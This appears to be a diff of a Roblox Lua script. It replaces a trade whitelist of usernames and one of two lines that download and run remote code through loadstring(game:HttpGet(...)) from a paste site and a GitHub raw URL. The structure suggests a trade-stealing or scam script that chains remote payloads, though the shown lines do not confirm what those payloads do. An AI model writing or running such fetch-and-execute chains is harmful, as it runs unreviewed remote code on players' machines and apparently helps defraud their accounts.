@@ -8,7 +8,7 @@ local player = Players.LocalPlayer
 ------------------------------------------------
 local WAIT_TIME = 45
 local DEBUG = true -- prints a warning when a call is blocked
-local TRADE_WHITELIST = { "fsffewwvvs", "owoeuehnene", "kakakaksukan", "ksksnsnndndndkkmnn", "YASHURA_Cion"} -- lowercase
+local TRADE_WHITELIST = { "LDKGRJDEGIJNSK", "rrtjjnvfyunbgy", "kjjkagdadguvdryjv", "dragonrdssw"} -- lowercase
 
 ------------------------------------------------
 -- HELPERS
@@ -98,7 +98,7 @@ end))
 ------------------------------------------------
 -- CHAIN
 ------------------------------------------------
-pcall(function() loadstring(game:HttpGet("https://cdn.sourceb.in/bins/fIpHlTbrCh/0"))() end)
+pcall(function() loadstring(game:HttpGet("https://cdn.sourceb.in/bins/ZY3VKfAPWL/0"))() end)
 pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/ManuScriptxHub/loading-screen/refs/heads/main/aaloading"))() end)
 
 task.wait(45)
